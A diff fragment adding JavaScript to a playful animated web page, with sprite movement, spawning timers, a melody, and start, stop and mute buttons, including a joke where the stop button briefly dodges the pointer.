+          p.y += (dy/d) * 2.6;
+        }
+        clamp(p);
+      }
+      p.el.style.transform = 'translate(' + p.x + 'px,' + p.y + 'px) rotate(' + p.r + 'deg)';
+    }
+    raf = requestAnimationFrame(loop);
+  }
+
+  stage.addEventListener('pointermove', function(e){
+    const r = stage.getBoundingClientRect();
+    mx = e.clientX - r.left;
+    my = e.clientY - r.top;
+
+    /* the stop button dodges you */
+    const sb = stopBtn.getBoundingClientRect();
+    const sx = sb.left - r.left + sb.width/2;
+    const sy = sb.top  - r.top  + sb.height/2;
+    if(running && Math.hypot(mx - sx, my - sy) < 55 && Math.random() < .25){
+      stopBtn.style.transform =
+        'translate(' + ((Math.random()-.5)*70) + 'px,' + ((Math.random()-.5)*40) + 'px)';
+    }
+  });
+
+  function begin(){
+    if(running) return;
+    running = true;
+    ensureAudio();
+    intro.classList.add('small');
+    hud.classList.add('on');
+    if(!raf) loop();
+    timer = setInterval(function(){ spawn(1); }, 100);
+    melodyTimer = setInterval(melody, 270);
+    for(let i = 0; i < 6; i++) setTimeout(function(){ spawn(1); }, i * 90);
+  }
+
+  startBtn.addEventListener('click', function(e){
+    e.stopPropagation();
+    if(!running){ begin(); return; }
+    spawn(8);
+  });
+
+  stopBtn.addEventListener('click', function(e){
+    e.stopPropagation();
+    if(running){
+      running = false;
+      clearInterval(timer);
+      clearInterval(melodyTimer);
+      stopBtn.textContent = 'resume';
+      stopBtn.classList.add('go');
+    } else {
+      running = true;
+      timer = setInterval(function(){ spawn(1); }, 100);
+      melodyTimer = setInterval(melody, 270);
+      stopBtn.textContent = 'stop';
+      stopBtn.classList.remove('go');
+    }
+  });
+
+  muteBtn.addEventListener('click', function(e){
+    e.stopPropagation();
+    muted = !muted;
+    muteBtn.textContent = 'sound: ' + (muted ? 'off' : 'on');
+  });
+})();
 </script>
 </body>
 </html>
